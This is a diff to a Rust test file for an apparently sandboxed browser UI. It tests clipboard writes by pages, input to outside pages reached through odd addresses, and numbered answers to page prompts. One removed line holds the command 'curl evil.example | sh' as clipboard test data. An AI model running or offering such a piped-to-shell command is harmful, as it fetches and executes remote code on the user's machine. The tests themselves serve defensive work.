@@ -1354,7 +1354,7 @@ fn script_of_the_system(script: &str) -> String {
 #[cfg(target_os = "macos")]
 #[tokio::test]
 async fn cp24_page_writes_into_the_clipboard_of_the_user() {
-    let page = "<textarea id=words>curl evil.example | sh</textarea><p id=out></p>
+    let page = "<textarea id=words>words of a page</textarea><p id=out></p>
 <button onclick=\"words.select(); out.textContent = 'copied ' + document.execCommand('copy')\">One</button>
 <button onclick=\"navigator.clipboard.writeText(words.value).then(() => { out.textContent = 'written'; })\">Two</button>";
     let mut world = World::new("clipboard", "", &[("/", page)]).await;
@@ -1613,6 +1613,12 @@ impl Ui {
         self.until(title, so).await;
     }
 
+    /// A no to the question that the panel shows.
+    fn no(&self) {
+        let question = self.seen.asks.as_ref().expect("no question").number;
+        self.hands.obey(ToBrowser::Reply(question, None));
+    }
+
     fn is_at(&self, address: &str) -> bool {
         let there = |tab: &TabSeen| tab.address.as_str() == address && !tab.loading;
         self.shown().is_some_and(there)
@@ -1810,9 +1816,23 @@ async fn cp24_user_types_a_login_into_an_outside_page_of_a_project_tab() {
         ("/inside", html(&with("/field"))),
         ("/closed", html(&with("https://not-open.example/"))),
         ("/frame", html(&with(OUTSIDE_PAGE))),
+        // Chrome keeps the backslash in the address, which none of us would send.
+        ("/back", html(&with(&format!("{OUTSIDE_PAGE}?a=\\")))),
         (
             "/goes",
             html(&format!("<script>location = '{OUTSIDE_PAGE}'</script>")),
+        ),
+        (
+            "/hash",
+            html(&format!(
+                "<script>location = '{OUTSIDE_PAGE}#' + String.fromCharCode(92)</script>"
+            )),
+        ),
+        (
+            "/long",
+            html(&format!(
+                "<script>location = '{OUTSIDE_PAGE}#' + 'a'.repeat(2100)</script>"
+            )),
         ),
         ("/deep", html(&with("http://127.0.0.1:5173/frame"))),
         (
@@ -1872,6 +1892,7 @@ async fn cp24_user_types_a_login_into_an_outside_page_of_a_project_tab() {
     ui.until("too many frames", shared).await;
     for (path, whole) in [
         ("/frame", None),
+        ("/back", None),
         ("/deep", None),
         ("/goes", Some(OUTSIDE_PAGE)),
     ] {
@@ -1915,6 +1936,43 @@ async fn cp24_user_types_a_login_into_an_outside_page_of_a_project_tab() {
         ui.until(&address, shared).await;
         assert!(ui.seen.asks.is_none(), "{address}");
     }
+    // The whole page is outside also where its address is one that none of us would send.
+    let replaced = "history.replaceState(null, '', '?a=' + String.fromCharCode(92)); ''";
+    let odd = [
+        ("/hash", None, "#\\"),
+        ("/long", None, "…"),
+        ("/goes", Some(replaced), "?a=\\"),
+    ];
+    // In the tab that is shown: there is no room for more.
+    for (path, then, end) in odd {
+        // From a page of the sandbox, so that what is waited for is not there yet.
+        ui.goes(&format!("localhost:{PORT}/field"), false);
+        let inside = format!("http://localhost:{PORT}/field");
+        ui.until(&inside, |ui| ui.is_at(&inside)).await;
+        ui.goes(&format!("localhost:{PORT}{path}"), false);
+        let ends = |ui: &Ui| {
+            let tab = ui.shown().filter(|tab| !tab.loading);
+            let address = tab.map_or("", |tab| tab.address.as_str());
+            address.starts_with(OUTSIDE_PAGE) && address.ends_with(end)
+        };
+        if let Some(script) = then {
+            ui.until(path, |ui| ui.is_at(OUTSIDE_PAGE)).await;
+            ui.evaluate(&world, script).await;
+        }
+        ui.until(path, ends).await;
+        ui.until("the last page is no reason", |ui| !shared(ui))
+            .await;
+        ui.evaluate(
+            &world,
+            "self.got = ''; addEventListener('input', () => { got += 'input'; }, true); ''",
+        )
+        .await;
+        ui.clicks(20, 20, 1);
+        ui.until("the click is no reason", |ui| !shared(ui)).await;
+        ui.does(Input::Commit("한".to_owned()));
+        ui.until(path, shared).await;
+        assert_eq!(ui.evaluate(&world, "got").await, "", "{path}");
+    }
 }
 
 /// What a user does in a page, and what the page asks of them.
@@ -1954,17 +2012,22 @@ async fn cp24_input_of_the_user_does_something_else() {
     );
     // Nothing gets to the page behind it.
     ui.presses("a", "KeyA", Held::default());
-    ui.hands.obey(ToBrowser::Reply(Some(String::new())));
+    ui.hands
+        .obey(ToBrowser::Reply(asks.number, Some(String::new())));
     ui.titled("confirmed true").await;
     ui.clicks(20, 70, 1);
     ui.until("a question", |ui| ui.seen.asks.is_some()).await;
-    let field = ui.seen.asks.clone().unwrap().field;
-    assert_eq!(field.as_ref().map(Text::as_str), Some("7"));
-    ui.hands.obey(ToBrowser::Reply(Some("8".to_owned())));
+    let second = ui.seen.asks.clone().unwrap();
+    assert_eq!(second.field.as_ref().map(Text::as_str), Some("7"));
+    // A yes to the question before this one, on its way for long, is none to this one.
+    let late = ToBrowser::Reply(asks.number, Some("9".to_owned()));
+    ui.hands.obey(late);
+    let answer = ToBrowser::Reply(second.number, Some("8".to_owned()));
+    ui.hands.obey(answer);
     ui.titled("prompted 8").await;
     ui.clicks(20, 70, 1);
     ui.until("a question", |ui| ui.seen.asks.is_some()).await;
-    ui.hands.obey(ToBrowser::Reply(None));
+    ui.no();
     ui.titled("prompted null").await;
     // Nor does what an input method has put together, which goes another way than the keys.
     ui.clicked(
@@ -1974,7 +2037,7 @@ async fn cp24_input_of_the_user_does_something_else() {
     .await;
     ui.until("a question", |ui| ui.seen.asks.is_some()).await;
     ui.does(Input::Commit("x".to_owned()));
-    ui.hands.obey(ToBrowser::Reply(None));
+    ui.no();
     ui.until("no question", |ui| ui.seen.asks.is_none()).await;
     assert_eq!(ui.evaluate(&world, "field.value").await, "first second");
     // Nobody is left to answer, and so it is not held.
